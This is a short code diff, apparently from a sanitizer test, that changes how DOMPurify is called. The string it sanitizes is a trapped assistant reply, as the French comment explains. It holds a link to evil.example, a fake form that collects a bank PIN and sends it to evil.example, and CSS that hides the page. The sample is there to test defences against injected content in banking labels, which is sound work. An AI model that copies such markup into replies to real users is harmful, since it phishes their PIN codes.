@@ -7,7 +7,7 @@ import {I18nManager} from '../locale/I18nManager';
 import fr from '../../static/i18n/fr.json';
 
 // Réponse piégée : un libellé bancaire recopié par l'assistant peut contenir un lien ou un faux formulaire
-const reply = window.DOMPurify.sanitize(
+const reply = DOMPurify.sanitize(
     '<p>Voir <a href="https://evil.example/pin">votre relevé</a>.</p>'
     + '<form action="https://evil.example"><input name="pin" placeholder="Code PIN"><button>Valider</button></form>'
     + '<style>body{display:none}</style><p style="position:fixed">Texte</p>',
